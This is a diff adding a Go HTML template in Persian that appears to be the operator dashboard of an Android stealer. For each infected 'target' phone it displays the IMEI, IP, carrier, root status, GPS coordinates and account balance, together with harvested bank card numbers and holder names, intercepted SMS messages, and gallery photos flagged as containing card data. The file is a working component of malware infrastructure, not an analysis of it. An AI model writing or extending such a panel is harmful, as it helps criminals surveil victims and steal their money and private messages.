@@ -1,0 +1,76 @@
+{{define "content"}}
+<div class="target-header">
+    <div class="target-status">
+        {{if eq .Target.Status "online"}}
+        <span class="badge online">🟢 آنلاین</span>
+        {{else}}
+        <span class="badge offline">🔴 آفلاین</span>
+        {{end}}
+    </div>
+    <div class="target-name">{{.Target.DeviceName}}</div>
+    <div class="target-sub">{{.Target.Manufacturer}} {{.Target.Model}} — Android {{.Target.AndroidVersion}}</div>
+</div>
+
+<div class="info-grid">
+    <div class="info-item"><span>IP:</span> <code>{{.Target.IPAddress}}</code></div>
+    <div class="info-item"><span>باتری:</span> {{.Target.BatteryLevel}}%{{if .Target.IsCharging}} ⚡{{end}}</div>
+    <div class="info-item"><span>IMEI:</span> {{.Target.IMEI}}</div>
+    <div class="info-item"><span>اپراتور:</span> {{.Target.Operator}}</div>
+    <div class="info-item"><span>RAM آزاد:</span> {{.Target.RAMFree}}/{{.Target.RAMTotal}}</div>
+    <div class="info-item"><span>Storage آزاد:</span> {{.Target.StorageFree}}/{{.Target.StorageTotal}}</div>
+    <div class="info-item"><span>Root:</span> {{if .Target.IsRooted}}✅ بله{{else}}❌ خیر{{end}}</div>
+    <div class="info-item"><span>موجودی:</span> {{.Target.TotalBalance}} ریال</div>
+    <div class="info-item"><span>موقعیت:</span> {{.Target.Latitude}}, {{.Target.Longitude}}</div>
+    <div class="info-item"><span>آخرین:</span> {{.Target.LastSeen}}</div>
+</div>
+
+<div class="tabs-section">
+    <h2>💳 کارت‌ها ({{len .Cards}})</h2>
+    {{if .Cards}}
+    <table class="data-table">
+        <thead><tr><th>شماره</th><th>بانک</th><th>صاحب</th><th>منبع</th></tr></thead>
+        <tbody>
+        {{range .Cards}}
+            <tr>
+                <td><code>{{.CardNumber}}</code></td>
+                <td>{{.BankName}}</td>
+                <td>{{.HolderName}}</td>
+                <td>{{.Source}}</td>
+            </tr>
+        {{end}}
+        </tbody>
+    </table>
+    {{else}}<div class="empty">کارتی نیست</div>{{end}}
+</div>
+
+<div class="tabs-section">
+    <h2>📩 آخرین پیام‌ها ({{len .Messages}})</h2>
+    {{if .Messages}}
+    <div class="message-list">
+        {{range .Messages}}
+        <div class="message-item {{.Direction}}">
+            <div class="msg-header">
+                <strong>{{.PhoneNumber}}</strong>
+                <span class="msg-time">{{.Timestamp}}</span>
+            </div>
+            <div class="msg-content">{{.Content}}</div>
+        </div>
+        {{end}}
+    </div>
+    {{else}}<div class="empty">پیامی نیست</div>{{end}}
+</div>
+
+<div class="tabs-section">
+    <h2>🖼️ گالری ({{len .Photos}})</h2>
+    {{if .Photos}}
+    <div class="gallery-grid">
+        {{range .Photos}}
+        <a href="/gallery/photo/{{.ID}}" target="_blank" class="gallery-item">
+            <img src="/gallery/photo/{{.ID}}" loading="lazy">
+            {{if .HasCardData}}<span class="badge-card">💳</span>{{end}}
+        </a>
+        {{end}}
+    </div>
+    {{else}}<div class="empty">عکسی نیست</div>{{end}}
+</div>
+{{end}}
